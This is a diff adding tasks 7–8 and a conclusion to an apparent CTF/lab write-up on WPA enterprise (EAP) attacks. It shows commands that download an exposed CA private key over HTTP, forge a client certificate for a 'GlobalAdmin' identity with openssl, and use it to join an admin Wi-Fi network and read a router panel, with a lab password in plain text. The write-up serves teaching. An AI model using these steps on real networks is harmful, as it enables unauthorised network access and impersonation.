@@ -526,12 +526,305 @@ user@ip-10-65-174-141:~$
 ```
 <br />
 
-
 #### Q: What is the password of the CONTOSO\Administrator account?
 A: S*************
 
 #### Q: Which EAP identity does the client send before the tunnel exists?
 A: CONTOSO\anonymous
+<br /><br />
+
+
+
+## Task 7: Why EAP-TLS Doesn't Fall In the Same Way 
+
+
+#### Q: Which EAP method defeats the rogue RADIUS, offline cracking, relay and spraying techniques alike?
+A: EAP-TLS 
+
+<br /><br />
+
+
+## Task 8: Stealing the Certificate Authority 
+
+For this task, we're provided the account CONTOSO\juan.tr on SSID: CorpNet. 
+
+
+```bash 
+user@ip-10-64-133-195:~$ cat > corpnet.conf <<EOF
+network={
+    ssid="CorpNet"
+    scan_ssid=1
+    key_mgmt=WPA-EAP
+    identity="CONTOSO\juan.tr"
+    password="bulldogs1234"
+    eap=PEAP
+    phase1="peapver=1"
+    phase2="auth=MSCHAPV2"
+}
+EOF
+user@ip-10-64-133-195:~$ ls
+corpnet.conf  Downloads   keystroke.log  Public     thinclient_drives  Videos
+Desktop       engagement  Music          README.md  tools              wordlists
+Documents     events.log  Pictures       Templates  user.log           wskeylogger.log
+
+user@ip-10-64-133-195:~$ sudo wpa_supplicant -Dnl80211 -i wlan1 -c corpnet.conf -B
+Successfully initialized wpa_supplicant
+user@ip-10-64-133-195:~$ sudo dhclient wlan1
+
+user@ip-10-64-133-195:~$ ip addr show wlan1
+8: wlan1: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc mq state UP group default qlen 1000
+    link/ether 02:00:00:00:01:00 brd ff:ff:ff:ff:ff:ff
+    inet 192.168.6.23/24 brd 192.168.6.255 scope global wlan1
+       valid_lft forever preferred_lft forever
+    inet6 fe80::ff:fe00:100/64 scope link 
+       valid_lft forever preferred_lft forever       
+```
+
+As shown above, our assigned internal IP address is 192.168.6.23. Since the task mentiones, directory listings are enabled on the gateway's IP of 192.168.6.1, made the below curl GET request: 
+
+```bash 
+user@ip-10-64-133-195:~$  curl -s http://192.168.6.1/.internalCA/
+
+<!DOCTYPE HTML PUBLIC "-//W3C//DTD HTML 4.01//EN" "http://www.w3.org/TR/html4/strict.dtd">
+<html>
+ <head>
+  <title>Index of /.internalCA</title>
+ </head>
+ <body>
+<h1>Index of /.internalCA</h1>
+  <table>
+   <tr><th valign="top"><img src="/icons/blank.gif" alt="[ICO]"></th><th><a href="?C=N;O=D">Name</a></th><th><a href="?C=M;O=A">Last modified</a></th><th><a href="?C=S;O=A">Size</a></th><th><a href="?C=D;O=A">Description</a></th></tr>
+   <tr><th colspan="5"><hr></th></tr>
+<tr><td valign="top"><img src="/icons/back.gif" alt="[PARENTDIR]"></td><td><a href="/">Parent Directory</a></td><td>&nbsp;</td><td align="right">  - </td><td>&nbsp;</td></tr>
+<tr><td valign="top"><img src="/icons/script.gif" alt="[   ]"></td><td><a href="ca.conf">ca.conf</a></td><td align="right">2026-09-14 19:27  </td><td align="right">1.1K</td><td>&nbsp;</td></tr>
+<tr><td valign="top"><img src="/icons/unknown.gif" alt="[   ]"></td><td><a href="ca.crt">ca.crt</a></td><td align="right">2026-09-14 19:27  </td><td align="right">1.7K</td><td>&nbsp;</td></tr>
+<tr><td valign="top"><img src="/icons/unknown.gif" alt="[   ]"></td><td><a href="ca.csr">ca.csr</a></td><td align="right">2026-09-14 19:27  </td><td align="right">1.1K</td><td>&nbsp;</td></tr>
+<tr><td valign="top"><img src="/icons/unknown.gif" alt="[   ]"></td><td><a href="ca.ext">ca.ext</a></td><td align="right">2026-09-14 19:27  </td><td align="right">360 </td><td>&nbsp;</td></tr>
+<tr><td valign="top"><img src="/icons/unknown.gif" alt="[   ]"></td><td><a href="ca.key">ca.key</a></td><td align="right">2026-09-14 19:27  </td><td align="right">1.6K</td><td>&nbsp;</td></tr>
+<tr><td valign="top"><img src="/icons/unknown.gif" alt="[   ]"></td><td><a href="ca.serial">ca.serial</a></td><td align="right">2026-09-14 19:27  </td><td align="right">  3 </td><td>&nbsp;</td></tr>
+<tr><td valign="top"><img src="/icons/unknown.gif" alt="[   ]"></td><td><a href="ca.srl">ca.srl</a></td><td align="right">2026-09-14 19:27  </td><td align="right"> 41 </td><td>&nbsp;</td></tr>
+<tr><td valign="top"><img src="/icons/script.gif" alt="[   ]"></td><td><a href="client.conf">client.conf</a></td><td align="right">2026-09-14 19:27  </td><td align="right">1.1K</td><td>&nbsp;</td></tr>
+<tr><td valign="top"><img src="/icons/unknown.gif" alt="[   ]"></td><td><a href="client.crt">client.crt</a></td><td align="right">2026-09-14 19:27  </td><td align="right">1.4K</td><td>&nbsp;</td></tr>
+<tr><td valign="top"><img src="/icons/unknown.gif" alt="[   ]"></td><td><a href="client.csr">client.csr</a></td><td align="right">2026-09-14 19:27  </td><td align="right">1.0K</td><td>&nbsp;</td></tr>
+<tr><td valign="top"><img src="/icons/unknown.gif" alt="[   ]"></td><td><a href="client.ext">client.ext</a></td><td align="right">2026-09-14 19:27  </td><td align="right">144 </td><td>&nbsp;</td></tr>
+<tr><td valign="top"><img src="/icons/unknown.gif" alt="[   ]"></td><td><a href="client.key">client.key</a></td><td align="right">2026-09-14 19:27  </td><td align="right">1.6K</td><td>&nbsp;</td></tr>
+<tr><td valign="top"><img src="/icons/unknown.gif" alt="[   ]"></td><td><a href="client.pem.crt">client.pem.crt</a></td><td align="right">2026-09-14 19:27  </td><td align="right">3.1K</td><td>&nbsp;</td></tr>
+<tr><td valign="top"><img src="/icons/text.gif" alt="[TXT]"></td><td><a href="createCert.sh">createCert.sh</a></td><td align="right">2026-09-14 19:27  </td><td align="right">5.5K</td><td>&nbsp;</td></tr>
+<tr><td valign="top"><img src="/icons/script.gif" alt="[   ]"></td><td><a href="server.conf">server.conf</a></td><td align="right">2026-09-14 19:27  </td><td align="right">1.1K</td><td>&nbsp;</td></tr>
+<tr><td valign="top"><img src="/icons/unknown.gif" alt="[   ]"></td><td><a href="server.crt">server.crt</a></td><td align="right">2026-09-14 19:27  </td><td align="right">1.7K</td><td>&nbsp;</td></tr>
+<tr><td valign="top"><img src="/icons/unknown.gif" alt="[   ]"></td><td><a href="server.csr">server.csr</a></td><td align="right">2026-09-14 19:27  </td><td align="right">1.0K</td><td>&nbsp;</td></tr>
+<tr><td valign="top"><img src="/icons/unknown.gif" alt="[   ]"></td><td><a href="server.ext">server.ext</a></td><td align="right">2026-09-14 19:27  </td><td align="right">614 </td><td>&nbsp;</td></tr>
+<tr><td valign="top"><img src="/icons/unknown.gif" alt="[   ]"></td><td><a href="server.key">server.key</a></td><td align="right">2026-09-14 19:27  </td><td align="right">1.6K</td><td>&nbsp;</td></tr>
+   <tr><th colspan="5"><hr></th></tr>
+</table>
+<address>Apache/2.4.66 (Debian) Server at 192.168.6.1 Port 80</address>
+</body></html>
+user@ip-10-64-133-195:~$
+```
+The task mentions most of these are harmless, however - the admins also included three private keys: 
+
+- server.key:<br /> 
+    is the private key of the RADIUS server, and with it we could stand up a RADIUS server that the genuine authority vouches for. 
+
+- client.key:<br /> 
+    is the private key of one issued identity, and it is in one of the trimmed sections of the listing. 
+
+- ca.key: <br /> 
+    is <b>the private key of the certificate authority.</b> 
+
+ca.key should only exist in one place, kept offline wherever possible, and should not be sitting on a web server that any associated client can reach.
+
+
+### Grabbig the ca.key 
+
+Grabbed the /.internalCA/ca.crt and /.internalCA/ca.key files from the web server for my local ~/ca directory: 
+
+```bash 
+user@ip-10-64-133-195:~$ mkdir -p ~/ca && cd ~/ca
+user@ip-10-64-133-195:~/ca$ curl -s -O http://192.168.6.1/.internalCA/ca.crt
+user@ip-10-64-133-195:~/ca$ curl -s -O http://192.168.6.1/.internalCA/ca.key
+user@ip-10-64-133-195:~/ca$ ls
+ca.crt  ca.key
+user@ip-10-64-133-195:~/ca$ head -1 ca.key
+-----BEGIN RSA PRIVATE KEY-----
+```
+
+### Minting a Certificate the Network Will Trust
+
+A RADIUS server accepts any client certificate that is signed by an authority it trusts. 
+
+Sine we hold the private key of that authority - <b>ca.key</b> - we can issue credentials for any identity at all, and the network cannot tell them apart from the ones it issued itself.
+
+### The openssl steps that created the self-signed Certificate with the stolen private "ca.key" 
+
+- Created a new key - ```openssl req -newkey```
+- then a (self) signing request with openssl -req - ```openssl x509 -req```
+- then signed that request with that stolen authority key.
+
+```bash 
+user@ip-10-64-133-195:~/ca$ openssl req -newkey rsa:2048 -nodes -keyout attacker.key -out attacker.csr -subj '/C=ES/O=CONTOSO/CN=GLOBAL\\GlobalAdmin'
+.+.....*********
+#....
+... ++++++++++++++++++++
+-----
+
+user@ip-10-64-133-195:~/ca$ openssl x509 -req -in attacker.csr -CA ca.crt -CAkey ca.key -CAcreateserial -out attacker.crt -days 365
+
+Certificate request self-signature ok
+subject=C = ES, O = CONTOSO, CN = GLOBAL\\GlobalAdmin
+```
+
+Verified that the above worked: 
+
+```bash 
+user@ip-10-64-133-195:~/ca$ openssl verify -CAfile ca.crt attacker.crt
+attacker.crt: OK
+```
+The -CAfile option gives openssl verify an authority to check the certificate against, and the OK in the result says that attacker.crt chains back to ca.crt. Any party that trusts this authority will accept the certificate.
+
+
+
+Added a secure.conf file that uses the new forged CA certificate (attacker.crt) and it's key (attacker.key), signed with the help of the stolen "ca.key": 
+
+```bash 
+user@ip-10-64-133-195:~/ca$ touch secure.conf
+user@ip-10-64-133-195:~/ca$ ls
+attacker.crt  attacker.csr  attacker.key  ca.crt  ca.key  ca.srl  secure.conf
+user@ip-10-64-133-195:~/ca$ nano secure.conf 
+user@ip-10-64-133-195:~/ca$ cat secure.conf 
+network={
+    ssid="CorpNet-Secure"
+    scan_ssid=1
+    key_mgmt=WPA-EAP
+    eap=TLS
+    identity="GLOBAL\GlobalAdmin"
+    ca_cert="/home/user/ca/ca.crt"
+    client_cert="/home/user/ca/attacker.crt"
+    private_key="/home/user/ca/attacker.key"
+}
+user@ip-10-64-133-195:~/ca$ 
+```
+
+Our CorpNet supplicant from earlier still owns wlan1, so we would have to release the radio before we bring the new profile up on it.
+
+```bash 
+user@ip-10-64-133-195:~/ca$ sudo pkill -f 'wpa_supplicant.*wlan1'
+
+user@ip-10-64-133-195:~/ca$ sudo wpa_supplicant -Dn180211 -i wlan1 -c secure.conf -B
+Successfully initialized wpa_supplicant
+wlan1: Unsupported driver 'n180211'
+wlan1: CTRL-EVENT-DSCP-POLICY clear_all
+
+#misspelled "-Dn180211" above with "1" instead of an "l": 
+user@ip-10-64-133-195:~/ca$ sudo pkill -f 'wpa_supplicant.*wlan1'
+user@ip-10-64-133-195:~/ca$ sudo wpa_supplicant -Dnl80211 -i wlan1 -c secure.conf -B
+Successfully initialized wpa_supplicant
+
+user@ip-10-64-133-195:~/ca$ sudo iw dev wlan1 link
+Connected to f0:9f:c2:71:22:17 (on wlan1)
+	SSID: CorpNet-Secure
+	freq: 5220
+	RX: 34852 bytes (406 packets)
+	TX: 4267 bytes (19 packets)
+	signal: -27 dBm
+	rx bitrate: 6.0 MBit/s
+	tx bitrate: 54.0 MBit/s
+
+	bss flags:	short-slot-time
+	dtim period:	2
+	beacon int:	100
+
+user@ip-10-64-133-195:~/ca$ sudo dhclient -v wlan1
+
+Internet Systems Consortium DHCP Client 4.4.3-P1
+Copyright 2004-2022 Internet Systems Consortium.
+All rights reserved.
+For info, please visit https://www.isc.org/software/dhcp/
+
+Listening on LPF/wlan1/02:00:00:00:01:00
+Sending on   LPF/wlan1/02:00:00:00:01:00
+Sending on   Socket/fallback
+DHCPREQUEST for 192.168.6.23 on wlan1 to 255.255.255.255 port 67
+DHCPNAK from 192.168.8.1
+DHCPDISCOVER on wlan1 to 255.255.255.255 port 67 interval 3
+DHCPDISCOVER on wlan1 to 255.255.255.255 port 67 interval 4
+DHCPOFFER of 192.168.8.23 from 192.168.8.1
+DHCPREQUEST for 192.168.8.23 on wlan1 to 255.255.255.255 port 67
+DHCPACK of 192.168.8.23 from 192.168.8.1
+bound to 192.168.8.23 -- renewal in 39192 seconds.
+user@ip-10-64-133-195:~/ca$ 
+```
+
+From the above output, it can be observed that 
+- wlan1 is connected to CorpNet-Secure 
+- DHCP has handed us 192.168.8.23. 
+
+Earlier in this task we downloaded the authority's private key from the web server on the CorpNet gateway, 
+and our certificate was signed with that key. 
+
+The RADIUS server checked the certificate against the authority that it trusts,
+ found it correctly signed, and admitted the station.
+
+
+### Reading the WiFi Gateway's Admin Panel
+
+Our station now has an address on 192.168.8.0/24, a subnet that none of the earlier attacks reached. 
+
+The gateway for that subnet serves the same panel, and that panel takes account of the network a request arrives from. When we request the login page, the panel opens a session and then redirects, so we have to follow the redirect and send the session cookie with the request that follows. Finally, we can read the panel with curl.
+
+```bash
+user@ip-10-64-133-195:~/ca$ curl -s -L -c /tmp/cookie.txt -b /tmp/cookie.txt http://192.168.8.1/login.php
+#The curl -L option follows the redirect that the panel issues, so what comes back to us is the page behind the login. 
+# The source of that page holds the following lines.
+<!DOCTYPE html>
+<html>
+<head>
+    <title>WiFi Router Configuration</title>
+    <link rel="stylesheet" href="style.css">
+</head>
+<body>
+<script src="script.js"></script>
+<div class="content">
+    Welcome GLOBAL\GlobalAdmin<br><br>Flag: <button onclick="copyFlagToClipboard('THM{b7***********************************b0a}')">THM{b7***********************************b0a}</button><br><br><br><br>Congratulation! You have logged into password protected page. 
+<a href="logout.php">Click here</a> to Logout.
+<div style="text-align:center; margin-top:40px; font-size:12px; color:#888;">
+  <a href="#" target="_blank" style="color:#888; text-decoration:none;">
+    Guest Wi-Fi  
+  </a>
+  © 
+  <a href="#" target="_blank" style="color:#888; text-decoration:none;">
+    2026  </a>
+</div>
+
+</div>
+</body>
+</html>
+user@ip-10-64-133-195:~/ca$ 
+```
+
+No login form appeared, because the panel relies on the administrative subnet being hard to reach and already treats any station on it as the global administrator.
+
+In this task, we downloaded the private key of the authority from the gateway, signed a client certificate with it, joined the administrative subnet through CorpNet-Secure, and read the panel. 
+<br />
+
+#### Q: What is the flag from CorpNet-Secure?
+A: THM{b7***********************************b0a}
+<br /><br />
+
+
+## Conclusion 
+
+Judge a WPA2 / WPA3 enterprise network's security by the weakest EAP authentication method it supports and how carefully the cert key material is kept. Note: home versions of WPA2 / WPA3 don't use EAP or RADIUS servers.  
+
+In many cases, real enterprise networks fail in both of these ways. A device that is too old to replace might keep a retired method alive for every account, and a readable directory might give away the keys that a strong method depends on.
+
+
+
+
+
+
+
+
 
 
 
